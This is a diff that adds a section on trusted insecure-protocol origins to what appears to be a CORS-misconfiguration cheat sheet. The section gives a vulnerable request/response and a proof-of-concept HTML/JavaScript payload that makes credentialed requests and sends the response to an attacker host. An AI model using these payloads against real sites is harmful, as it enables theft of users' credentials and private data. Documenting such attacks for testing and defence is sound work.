@@ -12,6 +12,7 @@
     * [XSS on Trusted Origin](#xss-on-trusted-origin)
     * [Wildcard Origin without Credentials](#wildcard-origin-without-credentials)
     * [Expanding the Origin](#expanding-the-origin)
+    * [Trusted Insecure Protocols](#trusted-insecure-protocols)
 * [Labs](#labs)
 * [References](#references)
 
@@ -250,6 +251,45 @@ req.send();
 function reqListener() {
     location='//attacker.net/log?key='+this.responseText; 
 };
+```
+### Trusted Insecure Protocols
+
+If the server whitelists HTTP subdomains of its own domain, an attacker can exploit this by hijacking traffic to any HTTP subdomain via a man-in-the-middle attack. Since the subdomain uses HTTP (unencrypted), the attacker can inject malicious JavaScript that makes credentialed CORS requests to the target.
+
+#### Vulnerable Implementation
+
+```ps1
+GET /endpoint HTTP/1.1
+Host: victim.example.com
+Origin: http://trusted.victim.example.com
+
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: http://trusted.victim.example.com
+Access-Control-Allow-Credentials: true
+
+{"[private API key]"}
+```
+
+#### Proof of Concept
+
+The attacker intercepts HTTP traffic to a trusted subdomain and injects:
+
+```html
+<html>
+    <body>
+        <script>
+            var req = new XMLHttpRequest();
+            req.onload = reqListener;
+            req.open('get', 'https://victim.example.com/endpoint', true);
+            req.withCredentials = true;
+            req.send();
+
+            function reqListener() {
+                location = '//attacker.net/log?key=' + encodeURIComponent(this.responseText);
+            };
+        </script>
+    </body>
+</html>
 ```
 
 ## Labs
